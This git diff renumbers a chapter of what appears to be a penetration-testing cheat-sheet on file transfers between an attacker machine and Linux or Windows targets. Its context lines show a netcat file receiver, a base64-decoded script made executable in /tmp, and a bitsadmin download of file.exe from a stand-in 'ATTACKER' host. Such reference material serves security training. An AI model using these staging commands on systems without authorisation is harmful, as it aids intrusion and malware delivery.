@@ -1,8 +1,8 @@
-# 09 — File Transfers — Linux & Windows
+# 08 — File Transfers — Linux & Windows
 
 [← Back to index](README.md)
 
-## 9.1 Serving Files from Attacker
+## 8.1 Serving Files from Attacker
 
 ```bash
 # Python HTTP server
@@ -24,7 +24,7 @@ python3 -m pyftpdlib -p 21 -w
 nc -lnvp 9999 > received_file
 ```
 
-## 9.2 File Transfer — Linux Target
+## 8.2 File Transfer — Linux Target
 
 ```bash
 # wget / curl
@@ -49,7 +49,7 @@ echo 'BASE64STRING' | base64 -d > /tmp/file.sh
 chmod +x /tmp/file.sh
 ```
 
-## 9.3 File Transfer — Windows Target
+## 8.3 File Transfer — Windows Target
 
 ```powershell
 # PowerShell download
@@ -73,4 +73,4 @@ bitsadmin /transfer job http://ATTACKER:8000/file.exe C:\Temp\file.exe
 
 ---
 
-[← Prev: 08 — Client-Side Attacks](08-client-side-attacks.md) | [Next: 10 — Shells & Payloads →](10-shells-and-payloads.md)
+[← Prev: 07 — Client-Side Attacks](07-client-side-attacks.md) | [Next: 09 — Shells & Payloads →](10-shells-and-payloads.md)
